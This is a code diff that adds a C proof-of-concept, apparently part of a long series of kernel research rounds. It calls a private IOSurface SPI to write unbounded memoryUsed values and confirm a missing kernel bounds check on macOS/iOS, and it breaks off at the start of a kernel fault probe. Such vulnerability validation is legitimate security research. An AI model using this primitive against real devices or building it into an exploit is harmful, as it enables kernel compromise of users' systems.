@@ -46791,6 +46791,261 @@ void r594_iosurface_api_fuzz(void) {
 }
 
 /* ===================================================================
+ * Round 597: Unbounded memoryUsed Write via IOSurface sel 31
+ *
+ * CONFIRMED on macOS 27.0 M1 Max. This test validates on iOS.
+ *
+ * The private SPI IOSurfaceSetCompressedTileDataRegionMemoryUsedOfPlane
+ * writes the kernel's per-plane memoryUsed field with NO bounds check
+ * against allocSize. We can set memoryUsed=0xFFFFFFFF on a 96KB surface.
+ *
+ * Key requirement: surface MUST use a planar pixel format (NV12/420v)
+ * so PlaneCount >= 1. Non-planar formats have PlaneCount=0 and the
+ * kernel SPI silently no-ops.
+ *
+ * Kernel setter at IOSurface::setCompressedTileDataRegionMemoryUsedOfPlane:
+ *   str w2, [x10, #0x0]  — stores memoryUsed directly, NO bounds check
+ * ================================================================== */
+void r597_memoryused_unbounded_write(void) {
+    rlog("=== Round 597: Unbounded memoryUsed Write (iOS Validation) ===\n\n");
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 1: Create NV12 planar surface ---- */
+    rlog("--- Phase 1: Create NV12 planar surface ---\n");
+
+    int w = 256, h = 256;
+    int fmt_nv12 = 0x34323076; /* '420v' = NV12 */
+
+    CFMutableDictionaryRef props = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    CFNumberRef nw = CFNumberCreate(NULL, kCFNumberIntType, &w);
+    CFNumberRef nh = CFNumberCreate(NULL, kCFNumberIntType, &h);
+    CFNumberRef nfmt = CFNumberCreate(NULL, kCFNumberIntType, &fmt_nv12);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceWidth"), nw);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceHeight"), nh);
+    CFDictionarySetValue(props, CFSTR("IOSurfacePixelFormat"), nfmt);
+
+    /* Per-plane info for NV12: plane0 = Y (256x256), plane1 = UV (128x128x2) */
+    CFMutableDictionaryRef plane0 = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    int p0w = 256, p0h = 256, p0bpr = 256, p0bpe = 1, p0off = 0, p0sz = 256*256;
+    CFNumberRef np0w = CFNumberCreate(NULL, kCFNumberIntType, &p0w);
+    CFNumberRef np0h = CFNumberCreate(NULL, kCFNumberIntType, &p0h);
+    CFNumberRef np0bpr = CFNumberCreate(NULL, kCFNumberIntType, &p0bpr);
+    CFNumberRef np0bpe = CFNumberCreate(NULL, kCFNumberIntType, &p0bpe);
+    CFNumberRef np0off = CFNumberCreate(NULL, kCFNumberIntType, &p0off);
+    CFNumberRef np0sz = CFNumberCreate(NULL, kCFNumberIntType, &p0sz);
+    CFDictionarySetValue(plane0, CFSTR("IOSurfacePlaneWidth"), np0w);
+    CFDictionarySetValue(plane0, CFSTR("IOSurfacePlaneHeight"), np0h);
+    CFDictionarySetValue(plane0, CFSTR("IOSurfacePlaneBytesPerRow"), np0bpr);
+    CFDictionarySetValue(plane0, CFSTR("IOSurfacePlaneBytesPerElement"), np0bpe);
+    CFDictionarySetValue(plane0, CFSTR("IOSurfacePlaneOffset"), np0off);
+    CFDictionarySetValue(plane0, CFSTR("IOSurfacePlaneSize"), np0sz);
+
+    CFMutableDictionaryRef plane1 = CFDictionaryCreateMutable(
+        kCFAllocatorDefault, 0,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    int p1w = 128, p1h = 128, p1bpr = 256, p1bpe = 2, p1off = 256*256, p1sz = 256*128;
+    CFNumberRef np1w = CFNumberCreate(NULL, kCFNumberIntType, &p1w);
+    CFNumberRef np1h = CFNumberCreate(NULL, kCFNumberIntType, &p1h);
+    CFNumberRef np1bpr = CFNumberCreate(NULL, kCFNumberIntType, &p1bpr);
+    CFNumberRef np1bpe = CFNumberCreate(NULL, kCFNumberIntType, &p1bpe);
+    CFNumberRef np1off = CFNumberCreate(NULL, kCFNumberIntType, &p1off);
+    CFNumberRef np1sz = CFNumberCreate(NULL, kCFNumberIntType, &p1sz);
+    CFDictionarySetValue(plane1, CFSTR("IOSurfacePlaneWidth"), np1w);
+    CFDictionarySetValue(plane1, CFSTR("IOSurfacePlaneHeight"), np1h);
+    CFDictionarySetValue(plane1, CFSTR("IOSurfacePlaneBytesPerRow"), np1bpr);
+    CFDictionarySetValue(plane1, CFSTR("IOSurfacePlaneBytesPerElement"), np1bpe);
+    CFDictionarySetValue(plane1, CFSTR("IOSurfacePlaneOffset"), np1off);
+    CFDictionarySetValue(plane1, CFSTR("IOSurfacePlaneSize"), np1sz);
+
+    CFMutableArrayRef planeInfo = CFArrayCreateMutable(kCFAllocatorDefault, 2, &kCFTypeArrayCallBacks);
+    CFArrayAppendValue(planeInfo, plane0);
+    CFArrayAppendValue(planeInfo, plane1);
+    CFDictionarySetValue(props, CFSTR("IOSurfacePlaneInfo"), planeInfo);
+
+    int alloc_sz = 256*256 + 256*128;
+    CFNumberRef nas = CFNumberCreate(NULL, kCFNumberIntType, &alloc_sz);
+    CFDictionarySetValue(props, CFSTR("IOSurfaceAllocSize"), nas);
+
+    IOSurfaceRef surf = IOSurfaceCreate(props);
+
+    CFRelease(props); CFRelease(nw); CFRelease(nh); CFRelease(nfmt);
+    CFRelease(plane0); CFRelease(plane1); CFRelease(planeInfo);
+    CFRelease(np0w); CFRelease(np0h); CFRelease(np0bpr); CFRelease(np0bpe); CFRelease(np0off); CFRelease(np0sz);
+    CFRelease(np1w); CFRelease(np1h); CFRelease(np1bpr); CFRelease(np1bpe); CFRelease(np1off); CFRelease(np1sz);
+    CFRelease(nas);
+
+    if (!surf) {
+        rlog("FATAL: NV12 surface creation failed\n");
+        return;
+    }
+
+    uint32_t sid = IOSurfaceGetID(surf);
+    size_t total_alloc = IOSurfaceGetAllocSize(surf);
+    size_t plane_count = IOSurfaceGetPlaneCount(surf);
+    rlog("Surface ID=%u allocSize=%zu planeCount=%zu format=0x%x\n",
+         sid, total_alloc, plane_count, (unsigned)IOSurfaceGetPixelFormat(surf));
+    if (g_log) fflush(g_log);
+
+    if (plane_count == 0) {
+        rlog("ERROR: PlaneCount=0 — planar format not recognized by kernel\n");
+        CFRelease(surf);
+        return;
+    }
+    rlog("  Plane count = %zu — planar format confirmed\n\n", plane_count);
+
+    /* ---- Phase 2: Resolve private SPI via dlsym ---- */
+    rlog("--- Phase 2: Resolve private SPI ---\n");
+
+    typedef void (*set_used_fn)(IOSurfaceRef, uint32_t plane, uint32_t used);
+    typedef uint32_t (*get_used_fn)(IOSurfaceRef, uint32_t plane);
+
+    set_used_fn set_used = (set_used_fn)dlsym(RTLD_DEFAULT,
+        "IOSurfaceSetCompressedTileDataRegionMemoryUsedOfPlane");
+    get_used_fn get_used = (get_used_fn)dlsym(RTLD_DEFAULT,
+        "IOSurfaceGetCompressedTileDataRegionMemoryUsedOfPlane");
+
+    rlog("  SET SPI: %p\n", (void *)set_used);
+    rlog("  GET SPI: %p\n", (void *)get_used);
+    if (g_log) fflush(g_log);
+
+    if (!set_used || !get_used) {
+        rlog("FATAL: Cannot resolve private SPI — not available on this OS\n");
+        CFRelease(surf);
+        return;
+    }
+    rlog("  Both SPI functions resolved\n\n");
+
+    /* ---- Phase 3: Baseline read ---- */
+    rlog("--- Phase 3: Baseline memoryUsed ---\n");
+    for (uint32_t p = 0; p < (uint32_t)plane_count; p++) {
+        uint32_t baseline = get_used(surf, p);
+        rlog("  Plane %u baseline memoryUsed = %u (0x%x)\n", p, baseline, baseline);
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 4: Set small test value ---- */
+    rlog("\n--- Phase 4: Small test value (0xDEAD) ---\n");
+    for (uint32_t p = 0; p < (uint32_t)plane_count; p++) {
+        set_used(surf, p, 0xDEAD);
+        uint32_t readback = get_used(surf, p);
+        rlog("  Plane %u: SET=0xDEAD, GET=0x%x (%u) — %s\n",
+             p, readback, readback,
+             readback == 0xDEAD ? "MATCH" : "MISMATCH");
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 5: Set 100x allocSize ---- */
+    rlog("\n--- Phase 5: Set 100x allocSize ---\n");
+    uint32_t big_val = (uint32_t)(total_alloc * 100);
+    for (uint32_t p = 0; p < (uint32_t)plane_count; p++) {
+        set_used(surf, p, big_val);
+        uint32_t readback = get_used(surf, p);
+        double ratio = (double)readback / (double)total_alloc;
+        rlog("  Plane %u: SET=%u, GET=%u — ratio=%.1fx allocSize\n",
+             p, big_val, readback, ratio);
+        if (readback == big_val) {
+            rlog("  *** CONFIRMED: memoryUsed %u >> allocSize %zu (%.0fx) ***\n",
+                 readback, total_alloc, ratio);
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 6: Set maximum (0xFFFFFFFF) ---- */
+    rlog("\n--- Phase 6: Set maximum 0xFFFFFFFF ---\n");
+    for (uint32_t p = 0; p < (uint32_t)plane_count; p++) {
+        set_used(surf, p, 0xFFFFFFFF);
+        uint32_t readback = get_used(surf, p);
+        double ratio = (double)readback / (double)total_alloc;
+        rlog("  Plane %u: SET=0xFFFFFFFF, GET=0x%x (%u)\n",
+             p, readback, readback);
+        if (readback == 0xFFFFFFFF) {
+            rlog("  *** CRITICAL: memoryUsed=4GB on %zu-byte surface (%.0fx) ***\n",
+                 total_alloc, ratio);
+            rlog("  *** NO BOUNDS CHECK IN KERNEL — VULNERABILITY CONFIRMED ***\n");
+        }
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 7: Verify persistence across lock/unlock ---- */
+    rlog("\n--- Phase 7: Persistence across lock/unlock ---\n");
+    set_used(surf, 0, 0xCAFEBABE);
+    rlog("  SET plane0 = 0xCAFEBABE\n");
+
+    uint32_t seed = 0;
+    IOSurfaceLock(surf, 0, &seed);
+    uint32_t during_lock = get_used(surf, 0);
+    rlog("  During lock: GET = 0x%x\n", during_lock);
+    IOSurfaceUnlock(surf, 0, &seed);
+    uint32_t after_unlock = get_used(surf, 0);
+    rlog("  After unlock: GET = 0x%x\n", after_unlock);
+    if (during_lock == 0xCAFEBABE && after_unlock == 0xCAFEBABE) {
+        rlog("  *** Value persists across lock/unlock cycles ***\n");
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 8: Map surface and examine memory layout ---- */
+    rlog("\n--- Phase 8: Mapped memory layout ---\n");
+    IOSurfaceLock(surf, 0, &seed);
+    void *base = IOSurfaceGetBaseAddress(surf);
+    rlog("  Base address: %p\n", base);
+    for (uint32_t p = 0; p < (uint32_t)plane_count; p++) {
+        void *pbase = IOSurfaceGetBaseAddressOfPlane(surf, p);
+        size_t pbpr = IOSurfaceGetBytesPerRowOfPlane(surf, p);
+        size_t pw = IOSurfaceGetWidthOfPlane(surf, p);
+        size_t ph = IOSurfaceGetHeightOfPlane(surf, p);
+        rlog("  Plane %u: addr=%p bpr=%zu w=%zu h=%zu offset=%ld\n",
+             p, pbase, pbpr, pw, ph,
+             pbase ? (long)((char *)pbase - (char *)base) : -1);
+    }
+    IOSurfaceUnlock(surf, 0, &seed);
+    if (g_log) fflush(g_log);
+
+    /* ---- Phase 9: Check other compressed tile getters ---- */
+    rlog("\n--- Phase 9: Compressed tile dimension getters ---\n");
+    typedef uint32_t (*get_bptd_fn)(IOSurfaceRef, uint32_t);
+    typedef uint32_t (*get_wct_fn)(IOSurfaceRef, uint32_t);
+    typedef uint32_t (*get_hct_fn)(IOSurfaceRef, uint32_t);
+    typedef uint32_t (*get_slices_fn)(IOSurfaceRef);
+
+    get_bptd_fn get_bptd = (get_bptd_fn)dlsym(RTLD_DEFAULT, "IOSurfaceGetBytesPerTileDataOfPlane");
+    get_wct_fn get_wct = (get_wct_fn)dlsym(RTLD_DEFAULT, "IOSurfaceGetWidthInCompressedTilesOfPlane");
+    get_hct_fn get_hct = (get_hct_fn)dlsym(RTLD_DEFAULT, "IOSurfaceGetHeightInCompressedTilesOfPlane");
+    get_slices_fn get_slices = (get_slices_fn)dlsym(RTLD_DEFAULT, "IOSurfaceGetSliceCount");
+
+    rlog("  BPTD=%p WCT=%p HCT=%p Slices=%p\n",
+         (void *)get_bptd, (void *)get_wct, (void *)get_hct, (void *)get_slices);
+    if (get_slices) rlog("  SliceCount = %u\n", get_slices(surf));
+    for (uint32_t p = 0; p < (uint32_t)plane_count; p++) {
+        uint32_t bptd = get_bptd ? get_bptd(surf, p) : 0;
+        uint32_t wct = get_wct ? get_wct(surf, p) : 0;
+        uint32_t hct = get_hct ? get_hct(surf, p) : 0;
+        rlog("  Plane %u: BPTD=%u WCT=%u HCT=%u\n", p, bptd, wct, hct);
+    }
+    if (g_log) fflush(g_log);
+
+    /* ---- Summary ---- */
+    rlog("\n--- SUMMARY ---\n");
+    rlog("Surface: ID=%u, allocSize=%zu, planes=%zu, format=NV12\n",
+         sid, total_alloc, plane_count);
+    uint32_t final0 = get_used(surf, 0);
+    uint32_t final1 = plane_count > 1 ? get_used(surf, 1) : 0;
+    rlog("Final memoryUsed: plane0=0x%x, plane1=0x%x\n", final0, final1);
+    if (final0 > total_alloc || final1 > total_alloc) {
+        rlog("*** VULNERABILITY CONFIRMED ON iOS: unbounded memoryUsed write ***\n");
+        rlog("*** Kernel setter has NO bounds check against allocSize ***\n");
+        rlog("*** IOSurface::setCompressedTileDataRegionMemoryUsedOfPlane ***\n");
+    }
+
+    CFRelease(surf);
+    rlog("\n=== Round 597 complete ===\n");
+    if (g_log) fflush(g_log);
+}
+
+/* ===================================================================
  * Round 589: AVE Driver Kernel Fault Probe
  *
  * Goal: trigger a reproducible kernel-side fault through the AppleAVE2
